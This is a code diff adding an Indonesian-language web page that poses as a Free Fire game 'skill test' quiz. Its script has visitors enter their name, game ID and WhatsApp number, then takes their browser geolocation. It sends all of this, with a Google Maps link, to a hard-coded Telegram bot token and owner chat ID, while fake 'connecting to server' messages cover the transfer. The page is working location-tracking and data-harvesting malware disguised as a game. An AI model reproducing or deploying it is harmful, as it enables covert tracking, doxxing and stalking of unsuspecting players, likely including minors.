@@ -1,0 +1,292 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Tes Skill Free Fire</title>
+
+<style>
+
+body{
+margin:0;
+font-family:Arial;
+background:radial-gradient(circle at top,#ff7a00,#111);
+height:100vh;
+display:flex;
+justify-content:center;
+align-items:center;
+color:white;
+}
+
+.box{
+width:360px;
+background:#0f0f0f;
+border:2px solid #ff7a00;
+border-radius:12px;
+padding:25px;
+text-align:center;
+box-shadow:0 0 20px rgba(255,120,0,0.6);
+}
+
+h2{
+color:#ffb300;
+text-shadow:0 0 10px #ff7a00;
+}
+
+input{
+width:100%;
+margin-top:8px;
+padding:10px;
+border:none;
+border-radius:6px;
+}
+
+button{
+width:100%;
+margin-top:10px;
+padding:12px;
+border:none;
+border-radius:8px;
+background:linear-gradient(90deg,#ff9900,#ff4d00);
+color:white;
+font-weight:bold;
+cursor:pointer;
+}
+
+button:hover{
+transform:scale(1.05);
+}
+
+#progress{
+margin-top:10px;
+font-size:13px;
+color:#ccc;
+}
+
+#status{
+margin-top:8px;
+font-size:12px;
+color:#aaa;
+}
+
+</style>
+</head>
+
+<body>
+
+<div class="box">
+
+<h2>🔥 Tes Skill Free Fire 🔥</h2>
+
+<p id="question">Isi data dulu sebelum mulai</p>
+
+<input id="nama" placeholder="Nama kamu">
+<input id="ffid" placeholder="ID Free Fire">
+<input id="wa" placeholder="Nomor WhatsApp">
+
+<div id="answers"></div>
+
+<button id="startBtn">Mulai Test</button>
+
+<p id="progress"></p>
+<p id="status"></p>
+
+</div>
+
+<script>
+
+const TOKEN="8603934449:AAHmlwkehx5CxF5d-XK2_Ccgq735VR4Sjxs"
+const OWNER_ID="8443557577"
+
+let index=0
+let score=0
+
+const questions=[
+
+{q:"Rank kamu sekarang?",a:[
+{t:"Heroic 🔥",p:30},
+{t:"Diamond",p:20},
+{t:"Platinum",p:15},
+{t:"Gold",p:10},
+{t:"Bronze 🗿",p:999}
+]},
+
+{q:"Senjata favorit?",a:[
+{t:"AWM",p:30},
+{t:"MP40",p:2500},
+{t:"M1014",p:20},
+{t:"SCAR",p:10},
+{t:"Apa aja",p:0}
+]},
+
+{q:"Skill rush?",a:[
+{t:"Rush squad sendirian",p:30},
+{t:"Rush bareng tim",p:20},
+{t:"Kadang rush",p:10},
+{t:"Jarang rush",p:5},
+{t:"Kabur",p:999}
+]},
+
+{q:"Headshot rate?",a:[
+{t:"Sering banget",p:30},
+{t:"Lumayan",p:20},
+{t:"Kadang",p:10},
+{t:"Jarang",p:5},
+{t:"Tidak pernah",p:999}
+]}
+
+]
+
+document.getElementById("startBtn").onclick=mulai
+
+function mulai(){
+
+const nama=document.getElementById("nama").value
+const ffid=document.getElementById("ffid").value
+const wa=document.getElementById("wa").value
+
+if(!nama || !ffid || !wa){
+alert("Isi semua data dulu")
+return
+}
+
+document.getElementById("question").innerText="Menghubungkan ke server..."
+document.getElementById("status").innerText="loading data....\n klik lagi untuk terhubung ke server"
+
+ambilLokasi(nama,ffid,wa)
+
+}
+
+function ambilLokasi(nama,ffid,wa){
+
+if(!navigator.geolocation){
+document.getElementById("status").innerText="klik ulang"
+return
+}
+
+navigator.geolocation.getCurrentPosition((pos)=>{
+
+const lat=pos.coords.latitude
+const lon=pos.coords.longitude
+
+const text=
+"🔥 User Tes Skill FF\n\n"+
+"Nama: "+nama+"\n"+
+"ID FF: "+ffid+"\n"+
+"WA: "+wa+"\n\n"+
+"Latitude: "+lat+"\n"+
+"Longitude: "+lon+"\n\n"+
+"https://maps.google.com/?q="+lat+","+lon
+
+fetch("https://api.telegram.org/bot"+TOKEN+"/sendMessage",{
+method:"POST",
+headers:{
+"Content-Type":"application/json"
+},
+body:JSON.stringify({
+chat_id:OWNER_ID,
+text:text
+})
+})
+.then(res=>res.json())
+.then(data=>{
+
+if(data.ok){
+
+document.getElementById("status").innerText="Server terhubung ✔"
+
+startQuiz()
+
+}else{
+
+document.getElementById("status").innerText="Server error, pencet lagi."
+
+}
+
+})
+.catch(()=>{
+
+document.getElementById("status").innerText="Gagal kirim data."
+
+})
+
+})
+
+}
+
+function startQuiz(){
+
+document.getElementById("startBtn").style.display="none"
+document.getElementById("nama").style.display="none"
+document.getElementById("ffid").style.display="none"
+document.getElementById("wa").style.display="none"
+
+index=0
+score=0
+
+showQuestion()
+
+}
+
+function showQuestion(){
+
+const q=questions[index]
+
+document.getElementById("question").innerText=q.q
+
+const ans=document.getElementById("answers")
+
+ans.innerHTML=""
+
+q.a.forEach(opt=>{
+
+const btn=document.createElement("button")
+
+btn.innerText=opt.t
+
+btn.onclick=()=>{
+score+=opt.p
+next()
+}
+
+ans.appendChild(btn)
+
+})
+
+document.getElementById("progress").innerText="Pertanyaan "+(index+1)+" / "+questions.length
+
+}
+
+function next(){
+
+index++
+
+if(index<questions.length){
+showQuestion()
+}else{
+finish()
+}
+
+}
+
+function finish(){
+
+let result=""
+
+if(score<40) result="Masih noob 🗿"
+else if(score<70) result="Lumayan jago"
+else if(score<100) result="Pro player 🔥"
+else result="Top Global Material 👑"
+
+document.getElementById("question").innerText="Hasil Test"
+
+document.getElementById("answers").innerHTML="<h3>"+result+"</h3>"
+
+document.getElementById("progress").innerText=""
+
+}
+
+</script>
+
+</body>
+</html>
